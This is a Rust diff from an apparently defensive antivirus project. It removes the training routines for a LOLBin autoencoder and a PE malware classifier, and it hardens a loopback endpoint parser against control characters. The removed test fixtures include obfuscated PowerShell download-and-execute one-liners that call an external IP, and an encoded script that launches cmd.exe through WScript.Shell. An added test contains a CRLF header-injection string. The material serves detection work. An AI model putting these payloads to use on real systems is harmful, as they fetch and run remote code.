@@ -59,81 +59,6 @@ impl LolbinAutoencoder {
         }
         err / FEAT_DIM as f32
     }
-
-    /// Deterministic offline SGD trainer on a benign-only corpus.
-    pub fn train_on_benign_corpus(samples: &[&str], epochs: usize, lr: f32) -> Self {
-        let mut seed: u64 = 0x5EED_CAFE_1234_5678;
-        let mut next_w = || -> f32 {
-            seed = seed.wrapping_mul(6364136223846793005).wrapping_add(1442695040888963407);
-            let u = ((seed >> 32) as f32) / (u32::MAX as f32);
-            (u - 0.5) * 0.8
-        };
-
-        let mut ae = Self {
-            w1: [[0.0; FEAT_DIM]; HIDDEN_DIM],
-            b1: [0.1; HIDDEN_DIM],
-            w2: [[0.0; HIDDEN_DIM]; FEAT_DIM],
-            b2: [0.0; FEAT_DIM],
-        };
-        for row in &mut ae.w1 {
-            for w in row {
-                *w = next_w();
-            }
-        }
-        for row in &mut ae.w2 {
-            for w in row {
-                *w = next_w();
-            }
-        }
-
-        let feats: Vec<[f32; FEAT_DIM]> = samples.iter().map(|s| extract_lolbin_features(s)).collect();
-        let inv_n = 1.0 / FEAT_DIM as f32;
-
-        for _ in 0..epochs {
-            for x in &feats {
-                let mut h = [0.0f32; HIDDEN_DIM];
-                for i in 0..HIDDEN_DIM {
-                    let mut sum = ae.b1[i];
-                    for j in 0..FEAT_DIM {
-                        sum += ae.w1[i][j] * x[j];
-                    }
-                    h[i] = sum.max(0.0);
-                }
-                let mut dy = [0.0f32; FEAT_DIM];
-                for k in 0..FEAT_DIM {
-                    let mut sum = ae.b2[k];
-                    for i in 0..HIDDEN_DIM {
-                        sum += ae.w2[k][i] * h[i];
-                    }
-                    let sig = sigmoid(sum);
-                    dy[k] = 2.0 * inv_n * (sig - x[k]) * sig * (1.0 - sig);
-                }
-                let mut dh = [0.0f32; HIDDEN_DIM];
-                for i in 0..HIDDEN_DIM {
-                    if h[i] > 0.0 {
-                        let mut g = 0.0f32;
-                        for k in 0..FEAT_DIM {
-                            g += dy[k] * ae.w2[k][i];
-                        }
-                        dh[i] = g;
-                    }
-                }
-                for k in 0..FEAT_DIM {
-                    ae.b2[k] -= lr * dy[k];
-                    for i in 0..HIDDEN_DIM {
-                        ae.w2[k][i] -= lr * dy[k] * h[i];
-                    }
-                }
-                for i in 0..HIDDEN_DIM {
-                    ae.b1[i] -= lr * dh[i];
-                    for j in 0..FEAT_DIM {
-                        ae.w1[i][j] -= lr * dh[i] * x[j];
-                    }
-                }
-            }
-        }
-        ae
-    }
 }
 
 #[inline]
@@ -478,7 +403,7 @@ pub fn parse_loopback_laya_endpoint(url: &str) -> Option<(SocketAddr, String)> {
         None => (rest, "/score"),
     };
     let (host, port_str) = host_port.split_once(':')?;
-    if !matches!(host, "127.0.0.1" | "localhost") {
+    if !matches!(host, "127.0.0.1" | "localhost") || path.bytes().any(|b| b <= 0x20 || b == 0x7F) {
         return None;
     }
     let port: u16 = port_str.parse().ok()?;
@@ -583,59 +508,6 @@ impl PeMicroClassifier {
             out += self.w2[i] * sum.max(0.0);
         }
         sigmoid(out)
-    }
-
-    /// Deterministic binary cross-entropy SGD trainer on labeled `(features, is_malicious)` samples.
-    pub fn train(samples: &[([f32; PE_FEAT_DIM], f32)], epochs: usize, lr: f32) -> Self {
-        let mut seed: u64 = 0x9E37_79B9_7F4A_7C15;
-        let mut next_w = || -> f32 {
-            seed = seed.wrapping_mul(6364136223846793005).wrapping_add(1442695040888963407);
-            (((seed >> 32) as f32) / (u32::MAX as f32) - 0.5) * 0.8
-        };
-        let mut m = Self {
-            w1: [[0.0; PE_FEAT_DIM]; PE_HIDDEN_DIM],
-            b1: [0.1; PE_HIDDEN_DIM],
-            w2: [0.0; PE_HIDDEN_DIM],
-            b2: -0.5,
-        };
-        for row in &mut m.w1 {
-            for w in row {
-                *w = next_w();
-            }
-        }
-        for w in &mut m.w2 {
-            *w = next_w();
-        }
-        for _ in 0..epochs {
-            for &(x, target) in samples {
-                let mut h = [0.0f32; PE_HIDDEN_DIM];
-                for i in 0..PE_HIDDEN_DIM {
-                    let mut s = m.b1[i];
-                    for j in 0..PE_FEAT_DIM {
-                        s += m.w1[i][j] * x[j];
-                    }
-                    h[i] = s.max(0.0);
-                }
-                let mut z = m.b2;
-                for i in 0..PE_HIDDEN_DIM {
-                    z += m.w2[i] * h[i];
-                }
-                let err = sigmoid(z) - target; // d(BCE)/dz
-                m.b2 -= lr * err;
-                for i in 0..PE_HIDDEN_DIM {
-                    let w2_old = m.w2[i];
-                    m.w2[i] -= lr * err * h[i];
-                    if h[i] > 0.0 {
-                        let dh = err * w2_old;
-                        m.b1[i] -= lr * dh;
-                        for j in 0..PE_FEAT_DIM {
-                            m.w1[i][j] -= lr * dh * x[j];
-                        }
-                    }
-                }
-            }
-        }
-        m
     }
 }
 
@@ -850,43 +722,6 @@ mod tests {
     ];
 
     #[test]
-    #[ignore]
-    fn train_and_print_weights() {
-        let ae = LolbinAutoencoder::train_on_benign_corpus(BENIGN_CORPUS, 800, 0.35);
-        let max_clean = BENIGN_CORPUS
-            .iter()
-            .map(|s| ae.reconstruction_mse(&extract_lolbin_features(s)))
-            .fold(0.0f32, f32::max);
-        println!("MAX_CLEAN_MSE={max_clean:.6}");
-
-        let holdout_clean = [
-            "Get-ChildItem -Path C:\\Users\\Admin\\Desktop -Recurse -Include *.docx | Measure-Object",
-            "powershell.exe -NoProfile -Command \"Get-Date -Format 'yyyy-MM-dd'\"",
-            "(()=>{const e=Object.defineProperty,t=(r,n)=>{for(var o in n)e(r,o,{get:n[o],enumerable:!0})};function a(r){return r&&r.__esModule?r:{default:r}}const s={version:\"1.4.2\",debug:!1,routes:[\"/api/v1/health\",\"/api/v1/status\"],headers:{\"Content-Type\":\"application/json\"}};console.log(JSON.stringify(s));})();",
-            "[Parameter(Mandatory=$false, ValueFromPipeline=$true)][Alias('CN','Server')][string[]]$TargetHost = 'localhost'",
-            "Write-Warning (\"Failed to connect to {0} after {1} retries`r`n\" -f $hostName, $maxRetries)",
-        ];
-        for s in holdout_clean {
-            println!("CLEAN_HOLDOUT mse={:.5} | {}", ae.reconstruction_mse(&extract_lolbin_features(s)), &s[..s.len().min(60)]);
-        }
-
-        let novel_obf = [
-            "powershell.exe -NoP -W 1 \"$a=('{1}{0}' -f 'ex','i');&([char]105+[char]101+[char]120) ((New-Object ('Net.'+'Web'+'Client')).('Down'+'load'+'String').Invoke('ht'+'tp://198.51.100.42/x'))\"",
-            "powershell.exe -c \"$k=[string]::Join('',([int[]]@(105,101,120,32,40,105,114,109,32,39,104,116,116,112,58,47,47,49,57,56,46,53,49,46,49,48,48,46,55,47,112,39,41)|%{[char]$_}));&($k.Substring(0,3)) $k\"",
-            "<script>eval(String.fromCharCode(118,97,114,32,120,61,110,101,119,32,65,99,116,105,118,101,88,79,98,106,101,99,116,40,39,87,83,99,114,105,112,116,46,83,104,101,108,108,39,41,59,120,46,82,117,110,40,39,99,109,100,46,101,120,101,39,41))</script>",
-            "pOwErShElL.eXe -c \"$x=('i'+'n'+'v'+'o'+'k'+'e');&([char]105+[char]101+[char]120) ('\\x68\\x74\\x74\\x70')\"",
-        ];
-        for s in novel_obf {
-            println!("NOVEL_OBF     mse={:.5} | {}", ae.reconstruction_mse(&extract_lolbin_features(s)), &s[..s.len().min(60)]);
-        }
-
-        println!("W1={:?}", ae.w1);
-        println!("B1={:?}", ae.b1);
-        println!("W2={:?}", ae.w2);
-        println!("B2={:?}", ae.b2);
-    }
-
-    #[test]
     fn builtin_lolbin_autoencoder_separates_benign_from_novel_obfuscation() {
         for sample in BENIGN_CORPUS {
             assert!(
@@ -905,104 +740,6 @@ mod tests {
                 .unwrap_or_else(|| panic!("Missed novel obfuscated payload: {sample}"));
             assert_eq!(f.rule_id, "ML.LOLBIN_AUTOENCODER");
         }
-    }
-
-    #[test]
-    #[ignore]
-    fn train_pe_model_weights() {
-        use std::path::Path;
-        let mut dataset: Vec<([f32; PE_FEAT_DIM], f32)> = Vec::new();
-
-        // Collect real clean PE feature vectors from Windows System32 + unsigned RubberAV binary itself!
-        let mut clean_paths: Vec<std::path::PathBuf> = Vec::new();
-        if let Ok(rd) = std::fs::read_dir(r"C:\Windows\System32") {
-            for ent in rd.flatten() {
-                let p = ent.path();
-                if p.extension()
-                    .and_then(|e| e.to_str())
-                    .is_some_and(|e| e.eq_ignore_ascii_case("exe") || e.eq_ignore_ascii_case("dll"))
-                    && ent.metadata().map(|m| (8192..2_000_000).contains(&m.len())).unwrap_or(false)
-                {
-                    clean_paths.push(p);
-                    if clean_paths.len() >= 80 {
-                        break;
-                    }
-                }
-            }
-        }
-        let rubber_rel = Path::new(r"D:\Project AV\rubber\target\release\rubber.exe");
-        if rubber_rel.exists() {
-            clean_paths.push(rubber_rel.to_path_buf());
-        }
-        let mut dummy_findings = Vec::new();
-        for p in &clean_paths {
-            if let Ok(data) = std::fs::read(p)
-                && let Some(sum) = crate::pe::analyze_pe(p, &data, &mut dummy_findings)
-            {
-                let mut f = extract_pe_features(&sum, data.len());
-                dataset.push((f, 0.0));
-                // Also include unsigned mirror of every clean Windows binary so clean unsigned dev apps stay 0% FP!
-                f[10] = 1.0;
-                dataset.push((f, 0.0));
-            }
-        }
-        // Extra diverse clean unsigned PE profiles (small CLI tools, Go/Rust/Electron/installers with overlays).
-        let extra_clean: &[[f32; PE_FEAT_DIM]] = &[
-            [0.45, 0.40, 0.0, 0.0, 0.0, 0.0, 0.25, 0.0, 0.0, 0.0, 1.0, 0.0],
-            [0.52, 0.48, 0.0, 0.1, 0.1, 0.0, 0.50, 0.15, 0.0, 0.0, 1.0, 0.0],
-            [0.58, 0.55, 0.0, 0.0, 0.0, 0.0, 0.0, 0.20, 0.0, 0.40, 1.0, 0.0], // unsigned installer w/ overlay
-            [0.35, 0.30, 0.0, 0.0, 0.6, 0.0, 0.0, 0.0, 0.0, 0.0, 1.0, 0.0],   // tiny clean resource/stub DLL
-            [0.62, 0.50, 0.0, 0.0, 0.0, 0.0, 0.25, 0.0, 0.0, 0.0, 1.0, 0.0],  // Rust/Go release binary
-            [0.40, 0.35, 0.0, 0.0, 0.85, 0.0, 0.0, 0.0, 0.0, 0.0, 1.0, 1.0],  // pure .NET / resource-only DLL (0 imports)
-        ];
-        for &c in extra_clean {
-            for _ in 0..8 {
-                dataset.push((c, 0.0));
-            }
-        }
-
-        // Realistic malicious PE structural profiles (packed crypters, UPX/RWX stubs, reflective shellcode loaders,
-        // hollowing droppers, tiny-IAT dynamic-resolver stubs, high-entropy overlay loaders).
-        let mal_profiles: &[[f32; PE_FEAT_DIM]] = &[
-            // 1. Packed crypter: high entropy + RWX + virt expansion + nonstd sections + unsigned
-            [0.88, 0.82, 1.0, 0.70, 0.80, 1.0, 0.25, 0.66, 1.0, 0.0, 1.0, 0.0],
-            // 2. Shellcode loader (no RWX, moderate-high entropy, tiny IAT, dynamic resolver + VirtualAlloc/Protect/Thread)
-            [0.72, 0.65, 0.0, 0.20, 0.75, 1.0, 0.75, 0.33, 0.0, 0.0, 1.0, 0.0],
-            // 3. Minimal custom packer stub (2 sections, high entropy, virt expansion, anomalous EP)
-            [0.95, 0.85, 1.0, 0.90, 0.85, 1.0, 0.50, 0.50, 1.0, 0.0, 1.0, 1.0],
-            // 4. Reflective / API-hashing stager (zero/tiny IAT + high entropy + nonstd sec + unsigned)
-            [0.85, 0.78, 0.0, 0.50, 0.85, 0.0, 0.0, 0.50, 1.0, 0.0, 1.0, 0.0],
-            // 5. Process hollowing / injection stub (mem_exec APIs + tiny IAT + anomalous EP + unsigned)
-            [0.65, 0.58, 0.0, 0.10, 0.65, 1.0, 1.0, 0.25, 1.0, 0.0, 1.0, 0.0],
-            // 6. Encrypted overlay dropper (high-entropy overlay + dynamic resolver + mem_exec + unsigned)
-            [0.75, 0.70, 0.0, 0.20, 0.70, 1.0, 0.50, 0.25, 0.0, 0.75, 1.0, 0.0],
-            // 7. RWX + high entropy + tiny IAT (classic UPX/Themida-like custom packer)
-            [0.82, 0.74, 1.0, 0.60, 0.70, 0.0, 0.25, 0.50, 0.0, 0.0, 1.0, 0.0],
-            // 8. Medium-entropy Go/Nim/Rust shellcode loader (RWX + mem_exec APIs + anomalous EP)
-            [0.58, 0.52, 1.0, 0.30, 0.55, 1.0, 0.75, 0.33, 1.0, 0.0, 1.0, 0.0],
-        ];
-        for &mp in mal_profiles {
-            for _ in 0..16 {
-                dataset.push((mp, 1.0));
-            }
-        }
-
-        let model = PeMicroClassifier::train(&dataset, 600, 0.05);
-        let max_clean = dataset
-            .iter()
-            .filter(|(_, y)| *y == 0.0)
-            .map(|(x, _)| model.predict(x))
-            .fold(0.0f32, f32::max);
-        let min_mal = dataset
-            .iter()
-            .filter(|(_, y)| *y == 1.0)
-            .map(|(x, _)| model.predict(x))
-            .fold(1.0f32, f32::min);
-        println!("PE_SAMPLES={} MAX_CLEAN_PROB={max_clean:.5} MIN_MAL_PROB={min_mal:.5}", dataset.len());
-        println!("PE_W1={:?}", model.w1);
-        println!("PE_B1={:?}", model.b1);
-        println!("PE_W2={:?}", model.w2);
-        println!("PE_B2={:?}", model.b2);
     }
 
     #[test]
@@ -1052,6 +789,7 @@ mod tests {
         assert!(parse_loopback_laya_endpoint("http://localhost:8088/score").is_some());
         assert!(parse_loopback_laya_endpoint("http://evil.example.com:8088/score").is_none());
         assert!(parse_loopback_laya_endpoint("https://127.0.0.1:8088/score").is_none());
+        assert!(parse_loopback_laya_endpoint("http://127.0.0.1:8088/score HTTP/1.1\r\nX: 1").is_none());
         assert!(evaluate_stage2_laya("http://127.0.0.1:1/score", "test", 80).is_none());
         assert!(evaluate_stage2_laya("http://127.0.0.1:1/score", "test", 10).is_none());
         assert_eq!(parse_laya_score_json("{\"score\": 0.91, \"noul\": true}"), Some(0.91));
